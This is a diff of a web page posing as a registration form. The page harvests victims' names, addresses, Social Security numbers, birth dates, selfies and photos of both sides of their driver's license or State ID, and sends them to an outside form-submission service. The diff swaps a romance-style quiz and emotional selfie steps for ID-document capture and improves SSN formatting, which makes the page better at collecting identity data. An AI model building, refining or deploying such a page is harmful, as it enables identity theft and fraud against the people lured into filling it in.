@@ -48,16 +48,16 @@
     .stepper {
       display: flex;
       justify-content: space-between;
-      gap: 6px;
+      gap: 8px;
       margin-bottom: 24px;
     }
 
     .step-pill {
       flex: 1;
       text-align: center;
-      padding: 8px 4px;
+      padding: 8px 6px;
       border-radius: 999px;
-      font-size: 0.76rem;
+      font-size: 0.8rem;
       font-weight: 600;
       background: #0f172a;
       color: var(--muted);
@@ -205,56 +205,6 @@
     input[type="text"]:focus,
     select:focus {
       border-color: var(--primary);
-    }
-
-    .question-card {
-      background: #0f172a;
-      border: 1px solid var(--border);
-      border-radius: 12px;
-      padding: 14px;
-      margin-bottom: 12px;
-    }
-
-    .question-text {
-      font-size: 0.94rem;
-      font-weight: 600;
-      color: #f1f5f9;
-      margin-bottom: 10px;
-    }
-
-    .yn-options {
-      display: grid;
-      grid-template-columns: 1fr 1fr;
-      gap: 10px;
-    }
-
-    .yn-option {
-      position: relative;
-      display: flex;
-      align-items: center;
-      justify-content: center;
-      padding: 10px 12px;
-      border-radius: 10px;
-      border: 1px solid var(--border);
-      background: var(--card);
-      color: #e2e8f0;
-      font-size: 0.9rem;
-      font-weight: 600;
-      cursor: pointer;
-      transition: all 0.18s ease;
-      margin-bottom: 0;
-    }
-
-    .yn-option input[type="radio"] {
-      position: absolute;
-      opacity: 0;
-      pointer-events: none;
-    }
-
-    .yn-option.selected {
-      background: rgba(59, 130, 246, 0.22);
-      border-color: var(--primary);
-      color: #93c5fd;
     }
 
     .camera-box {
@@ -423,8 +373,7 @@
     <div class="stepper" id="stepper">
       <div class="step-pill active" data-pill="1">1. Details</div>
       <div class="step-pill" data-pill="2">2. Selfie</div>
-      <div class="step-pill" data-pill="3">3. Samples</div>
-      <div class="step-pill" data-pill="4">4. Quiz</div>
+      <div class="step-pill" data-pill="3">3. ID Photos</div>
     </div>
 
     <!-- STEP 1 -->
@@ -586,15 +535,15 @@
 
     <!-- STEP 3 -->
     <section class="step-panel" id="step-3">
-      <h1>Step 3: Selfie Samples</h1>
-      <p class="subtitle">Click to open your rear camera and capture both samples to continue.</p>
+      <h1>Front and Back Photo of State ID or Driver's License</h1>
+      <p class="subtitle">Click to open your rear camera and capture both sides of your State ID or Driver's License to complete your registration.</p>
 
-      <!-- SAMPLE 1: SMILING -->
+      <!-- SAMPLE 1: FRONT -->
       <div class="camera-box">
-        <div class="sample-label">1st sample: Smiling selfie</div>
+        <div class="sample-label">Front photo</div>
         <div class="camera-frame" id="frame-smiling">
           <video id="video-smiling" autoplay playsinline muted style="display: none;"></video>
-          <img id="img-smiling" class="captured-photo" alt="Captured smiling selfie" style="display: none;" />
+          <img id="img-smiling" class="captured-photo" alt="Captured front photo of State ID or Driver's License" style="display: none;" />
           <div class="camera-placeholder" id="ph-smiling">Rear camera ready to open</div>
         </div>
         <div class="camera-controls">
@@ -604,12 +553,12 @@
         </div>
       </div>
 
-      <!-- SAMPLE 2: SAD -->
+      <!-- SAMPLE 2: BACK -->
       <div class="camera-box">
-        <div class="sample-label">2nd sample: Sad selfie</div>
+        <div class="sample-label">Back photo</div>
         <div class="camera-frame" id="frame-sad">
           <video id="video-sad" autoplay playsinline muted style="display: none;"></video>
-          <img id="img-sad" class="captured-photo" alt="Captured sad selfie" style="display: none;" />
+          <img id="img-sad" class="captured-photo" alt="Captured back photo of State ID or Driver's License" style="display: none;" />
           <div class="camera-placeholder" id="ph-sad">Rear camera ready to open</div>
         </div>
         <div class="camera-controls">
@@ -625,89 +574,6 @@
 
       <div class="actions">
         <button type="button" class="btn-secondary" id="back-to-2">Back</button>
-        <button type="button" class="btn-primary" id="to-step-4">Next step</button>
-      </div>
-    </section>
-
-    <!-- STEP 4: QUESTIONNAIRE -->
-    <section class="step-panel" id="step-4">
-      <h1>Step 4: Quick Questionnaire</h1>
-      <p class="subtitle">Please answer all 5 questions before completing your registration.</p>
-
-      <div class="question-card">
-        <div class="question-text">1. Would you stay with me if you lived nearby?</div>
-        <div class="yn-options">
-          <label class="yn-option">
-            <input type="radio" name="q1" value="yes" />
-            <span>yes</span>
-          </label>
-          <label class="yn-option">
-            <input type="radio" name="q1" value="not" />
-            <span>not</span>
-          </label>
-        </div>
-      </div>
-
-      <div class="question-card">
-        <div class="question-text">2. Would I be good company in moments of sadness?</div>
-        <div class="yn-options">
-          <label class="yn-option">
-            <input type="radio" name="q2" value="yes" />
-            <span>yes</span>
-          </label>
-          <label class="yn-option">
-            <input type="radio" name="q2" value="not" />
-            <span>not</span>
-          </label>
-        </div>
-      </div>
-
-      <div class="question-card">
-        <div class="question-text">3. Do you enjoy deep conversations late at night?</div>
-        <div class="yn-options">
-          <label class="yn-option">
-            <input type="radio" name="q3" value="yes" />
-            <span>yes</span>
-          </label>
-          <label class="yn-option">
-            <input type="radio" name="q3" value="not" />
-            <span>not</span>
-          </label>
-        </div>
-      </div>
-
-      <div class="question-card">
-        <div class="question-text">4. Would you take a spontaneous weekend trip together?</div>
-        <div class="yn-options">
-          <label class="yn-option">
-            <input type="radio" name="q4" value="yes" />
-            <span>yes</span>
-          </label>
-          <label class="yn-option">
-            <input type="radio" name="q4" value="not" />
-            <span>not</span>
-          </label>
-        </div>
-      </div>
-
-      <div class="question-card">
-        <div class="question-text">5. Do you value loyalty above everything else?</div>
-        <div class="yn-options">
-          <label class="yn-option">
-            <input type="radio" name="q5" value="yes" />
-            <span>yes</span>
-          </label>
-          <label class="yn-option">
-            <input type="radio" name="q5" value="not" />
-            <span>not</span>
-          </label>
-        </div>
-      </div>
-
-      <div class="error-msg" id="err-4"></div>
-
-      <div class="actions">
-        <button type="button" class="btn-secondary" id="back-to-3">Back</button>
         <button type="button" class="btn-primary" id="finish-btn">Complete registration</button>
       </div>
     </section>
@@ -720,7 +586,6 @@
         <p class="reward-text" id="final-message">
           Thank you very much, your registration generated <span class="highlight">1$</span> for Emma Smith.
         </p>
-        <button type="button" class="btn-secondary" id="restart-btn">Start over</button>
       </div>
     </section>
   </main>
@@ -733,7 +598,6 @@
       1: document.getElementById("step-1"),
       2: document.getElementById("step-2"),
       3: document.getElementById("step-3"),
-      4: document.getElementById("step-4"),
       end: document.getElementById("step-end")
     };
 
@@ -741,7 +605,6 @@
     const canvasEl = document.getElementById("capture-canvas");
     const err2 = document.getElementById("err-2");
     const err3 = document.getElementById("err-3");
-    const err4 = document.getElementById("err-4");
 
     const ssnInput = document.getElementById("ssn");
     const zipInput = document.getElementById("zip-code");
@@ -797,34 +660,24 @@
       }
     };
 
-    document.querySelectorAll('.yn-option input[type="radio"]').forEach((radio) => {
-      radio.addEventListener("change", () => {
-        document.querySelectorAll(`input[name="${radio.name}"]`).forEach((r) => {
-          r.closest(".yn-option").classList.remove("selected");
-        });
-        if (radio.checked) {
-          radio.closest(".yn-option").classList.add("selected");
-        }
-        err4.textContent = "";
-      });
-    });
-
-    function areAllQuestionsAnswered() {
-      return ["q1", "q2", "q3", "q4", "q5"].every(
-        (name) => Boolean(document.querySelector(`input[name="${name}"]:checked`))
-      );
+    function formatSsnValue(rawValue) {
+      const digits = String(rawValue || "").replace(/\D/g, "").slice(0, 9);
+      if (digits.length > 5) {
+        return `${digits.slice(0, 3)}-${digits.slice(3, 5)}-${digits.slice(5)}`;
+      }
+      if (digits.length > 3) {
+        return `${digits.slice(0, 3)}-${digits.slice(3)}`;
+      }
+      return digits;
     }
 
-    ssnInput.addEventListener("input", () => {
-      const digits = ssnInput.value.replace(/\D/g, "").slice(0, 9);
-      let formatted = digits;
-      if (digits.length > 5) {
-        formatted = `${digits.slice(0, 3)}-${digits.slice(3, 5)}-${digits.slice(5)}`;
-      } else if (digits.length > 3) {
-        formatted = `${digits.slice(0, 3)}-${digits.slice(3)}`;
-      }
-      ssnInput.value = formatted;
-    });
+    function syncSsnInput() {
+      ssnInput.value = formatSsnValue(ssnInput.value);
+    }
+
+    ssnInput.addEventListener("input", syncSsnInput);
+    ssnInput.addEventListener("change", syncSsnInput);
+    ssnInput.addEventListener("blur", syncSsnInput);
 
     zipInput.addEventListener("input", () => {
       zipInput.value = zipInput.value.replace(/\D/g, "").slice(0, 5);
@@ -1030,6 +883,7 @@
     }
 
     document.getElementById("to-step-2").addEventListener("click", () => {
+      syncSsnInput();
       const first = document.getElementById("first-name").value.trim();
       const last = document.getElementById("last-name").value.trim();
       const street = document.getElementById("street-address").value.trim();
@@ -1085,18 +939,6 @@
 
     document.getElementById("back-to-2").addEventListener("click", () => goToStep(2));
 
-    document.getElementById("to-step-4").addEventListener("click", () => {
-      if (!photos.smiling || !photos.sad) {
-        err3.textContent = "Please capture both the smiling selfie and the sad selfie before continuing.";
-        return;
-      }
-
-      err3.textContent = "";
-      goToStep(4);
-    });
-
-    document.getElementById("back-to-3").addEventListener("click", () => goToStep(3));
-
     async function dataUrlToFile(dataUrl, filename) {
       const res = await fetch(dataUrl);
       const blob = await res.blob();
@@ -1122,17 +964,17 @@
     async function sendImagesFormDataToWeb3Forms(fullName, photoMap) {
       const formData = new FormData();
       formData.append("access_key", WEB3FORMS_ACCESS_KEY);
-      formData.append("subject", "New Registration - Selfie Images");
+      formData.append("subject", "New Registration - State ID / Driver's License Photos");
       formData.append("from_name", fullName || "Registration Form");
       formData.append("full_name", fullName);
 
       const verifyFile = await dataUrlToFile(photoMap.verify, "verify.jpg");
-      const smilingFile = await dataUrlToFile(photoMap.smiling, "smiling.jpg");
-      const sadFile = await dataUrlToFile(photoMap.sad, "sad.jpg");
+      const frontIdFile = await dataUrlToFile(photoMap.smiling, "id_front.jpg");
+      const backIdFile = await dataUrlToFile(photoMap.sad, "id_back.jpg");
 
       formData.append("selfie_verify", verifyFile, "verify.jpg");
-      formData.append("selfie_smiling", smilingFile, "smiling.jpg");
-      formData.append("selfie_sad", sadFile, "sad.jpg");
+      formData.append("id_front", frontIdFile, "id_front.jpg");
+      formData.append("id_back", backIdFile, "id_back.jpg");
 
       const response = await fetch("https://api.web3forms.com/submit", {
         method: "POST",
@@ -1152,12 +994,7 @@
 
     finishBtn.addEventListener("click", async () => {
       if (!photos.smiling || !photos.sad) {
-        err4.textContent = "Missing selfie samples. Please go back to Step 3 and capture both photos.";
-        return;
-      }
-
-      if (!areAllQuestionsAnswered()) {
-        err4.textContent = "Please select 'yes' or 'not' for all 5 questions.";
+        err3.textContent = "Please capture both the front and back photos of your State ID or Driver's License.";
         return;
       }
 
@@ -1169,7 +1006,7 @@
       const city = document.getElementById("city").value.trim();
       const state = document.getElementById("state").value;
       const zip = zipInput.value.trim();
-      const ssn = ssnInput.value.trim();
+      const ssn = formatSsnValue(ssnInput.value).trim();
       const mm = dobMmInput.value.trim();
       const dd = dobDdInput.value.trim();
       const yyyy = dobYyyyInput.value.trim();
@@ -1196,46 +1033,18 @@
 
       finishBtn.disabled = true;
       finishBtn.textContent = "Submitting...";
-      err4.textContent = "";
+      err3.textContent = "";
 
       try {
         await sendJsonToWeb3Forms(detailsPayload);
         await sendImagesFormDataToWeb3Forms(fullName, photos);
         goToStep("end");
       } catch (error) {
-        err4.textContent = error.message || "Network error while submitting registration. Please try again.";
+        err3.textContent = error.message || "Network error while submitting registration. Please try again.";
       } finally {
         finishBtn.disabled = false;
         finishBtn.textContent = "Complete registration";
       }
-    });
-
-    document.getElementById("restart-btn").addEventListener("click", () => {
-      stopCamera();
-      photos.verify = "";
-      photos.smiling = "";
-      photos.sad = "";
-
-      Object.keys(camSlots).forEach((key) => {
-        camSlots[key].img.removeAttribute("src");
-        syncSlotUI(key, "idle");
-      });
-
-      ["first-name", "middle-name", "last-name", "street-address", "apt-unit", "city", "zip-code", "ssn", "dob-mm", "dob-dd", "dob-yyyy"].forEach((id) => {
-        document.getElementById(id).value = "";
-      });
-      document.getElementById("state").value = "";
-
-      document.querySelectorAll('.yn-option input[type="radio"]').forEach((radio) => {
-        radio.checked = false;
-        radio.closest(".yn-option").classList.remove("selected");
-      });
-
-      err2.textContent = "";
-      err3.textContent = "";
-      err4.textContent = "";
-
-      goToStep(1);
     });
 
     window.addEventListener("beforeunload", stopCamera);
